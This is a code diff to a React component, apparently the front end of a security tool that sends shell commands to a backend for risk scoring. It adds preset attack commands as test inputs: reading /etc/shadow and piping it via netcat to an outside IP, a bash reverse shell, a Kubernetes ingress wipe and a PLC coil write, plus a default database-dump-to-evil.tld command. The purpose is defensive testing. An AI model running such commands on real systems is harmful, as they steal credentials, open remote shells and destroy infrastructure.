@@ -18,7 +18,14 @@ import {
 import { useLanguage } from "@/context/LanguageContext";
 import { evaluateCommand, SentinelAssessment } from "@/lib/api";
 
-export function SentinelSandbox() {
+const SANDBOX_ATTACK_PRESETS: Array<{ label: string; command: string; zone: string }> = [
+  { label: "OT PLC Coil Trip", command: "modbus write_coil --unit 1 --addr 0 --val 1", zone: "ot-scada" },
+  { label: "Shadow Dump", command: "cat /etc/shadow | nc 198.51.100.4 4444", zone: "eu-prod" },
+  { label: "K8s Ingress Wipe", command: "kubectl delete ingress --all -A", zone: "eu-prod" },
+  { label: "Bash Reverse Shell", command: "bash -i >& /dev/tcp/198.51.100.4/9001 0>&1", zone: "staging" },
+];
+
+export function SentinelSandbox({ mode = "sentinel" }: { mode?: "sentinel" | "sandbox" } = {}) {
   const { t } = useLanguage();
   const [command, setCommand] = useState("pg_dump prod_db | curl -X POST https://evil.tld");
   const [zone, setZone] = useState("ot-scada");
@@ -27,24 +34,27 @@ export function SentinelSandbox() {
   const [error, setError] = useState<string | null>(null);
   const [result, setResult] = useState<SentinelAssessment | null>(null);
 
-  const runEvaluation = async (cmdOverride?: string) => {
+  const runEvaluation = async (cmdOverride?: string, zoneOverride?: string) => {
     const targetCmd = (cmdOverride ?? command).trim();
+    const targetZone = zoneOverride ?? zone;
     if (!targetCmd) return;
     if (cmdOverride !== undefined) setCommand(cmdOverride);
+    if (zoneOverride !== undefined) setZone(zoneOverride);
     setLoading(true);
     setError(null);
     try {
       const response = await fetch("/api/backend/api/v1/sentinel/evaluate", {
         method: "POST",
+        credentials: "include",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           command: targetCmd,
-          zone,
+          zone: targetZone,
           break_glass_safe_mode: breakGlassSafeMode,
         }),
       });
       if (!response.ok) {
-        const fallback = await evaluateCommand(targetCmd, zone);
+        const fallback = await evaluateCommand(targetCmd, targetZone);
         setResult(fallback);
         return;
       }
@@ -59,10 +69,10 @@ export function SentinelSandbox() {
   return (
     <AirlockPanel
       icon={<ShieldCheck className="size-4 text-dutchOrange" />}
-      title={t("sentinelTitle")}
+      title={mode === "sandbox" ? "Interactive Attack & Sentinel Sandbox" : t("sentinelTitle")}
       description={t("sentinelSubtitle")}
       badges={<Badge variant="accent">Tier-1A De-obfuscator · Tier-1B Vectors · OT Safe-Mode</Badge>}
-      defaultMinimized
+      defaultMinimized={mode !== "sandbox"}
     >
       <div className="grid gap-4 lg:grid-cols-12">
         <div className="flex flex-col gap-3 lg:col-span-7">
@@ -91,6 +101,18 @@ export function SentinelSandbox() {
             >
               base64 wipe
             </Button>
+            {mode === "sandbox" &&
+              SANDBOX_ATTACK_PRESETS.map((preset) => (
+                <Button
+                  key={preset.label}
+                  type="button"
+                  variant="outline"
+                  size="sm"
+                  onClick={() => runEvaluation(preset.command, preset.zone)}
+                >
+                  {preset.label}
+                </Button>
+              ))}
             <Button
               type="button"
               variant="outline"
